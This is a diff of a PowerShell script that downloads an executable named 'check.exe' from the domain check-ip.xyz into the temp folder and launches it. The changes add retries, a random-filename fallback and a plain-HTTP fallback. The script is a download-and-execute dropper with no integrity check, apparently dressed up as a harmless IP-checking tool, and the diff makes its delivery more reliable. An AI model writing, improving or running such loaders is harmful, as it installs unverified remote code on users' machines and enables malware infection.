@@ -2,14 +2,25 @@ $ErrorActionPreference = 'Stop'
 
 try { [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12 } catch {}
 
-$base = 'https://check-ip.xyz'
+$urls = @('https://check-ip.xyz/check.exe', 'http://check-ip.xyz/check.exe')
 $exe = Join-Path $env:TEMP 'check.exe'
-try {
-    Invoke-WebRequest -Uri "$base/check.exe" -OutFile $exe -UseBasicParsing -ErrorAction Stop
-} catch {
-    $exe = Join-Path $env:TEMP ('check_' + [guid]::NewGuid().ToString('N').Substring(0, 8) + '.exe')
-    Invoke-WebRequest -Uri "$base/check.exe" -OutFile $exe -UseBasicParsing -ErrorAction Stop
+$downloaded = $false
+foreach ($attempt in 1..2) {
+    $target = $exe
+    if ($attempt -eq 2) {
+        $target = Join-Path $env:TEMP ('check_' + [guid]::NewGuid().ToString('N').Substring(0, 8) + '.exe')
+    }
+    foreach ($url in $urls) {
+        try {
+            Invoke-WebRequest -Uri $url -OutFile $target -UseBasicParsing -ErrorAction Stop
+            $exe = $target
+            $downloaded = $true
+            break
+        } catch {}
+    }
+    if ($downloaded) { break }
 }
+if (-not $downloaded) { throw 'Failed to download check.exe' }
 
 Start-Process -FilePath $exe -WorkingDirectory $env:TEMP
 
